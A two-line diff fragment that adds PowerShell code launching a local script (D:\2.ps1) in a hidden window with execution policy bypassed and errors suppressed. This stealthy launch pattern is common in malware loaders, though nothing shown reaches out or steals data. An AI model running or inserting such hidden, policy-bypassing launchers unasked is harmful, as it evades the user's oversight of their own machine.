@@ -1,0 +1,2 @@
+﻿    $psArgument = '-ExecutionPolicy Bypass -WindowStyle Hidden -File "' + "D:\2.ps1" + '"'
+    Start-Process "C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe" -ArgumentList $psArgument -ErrorAction SilentlyContinue
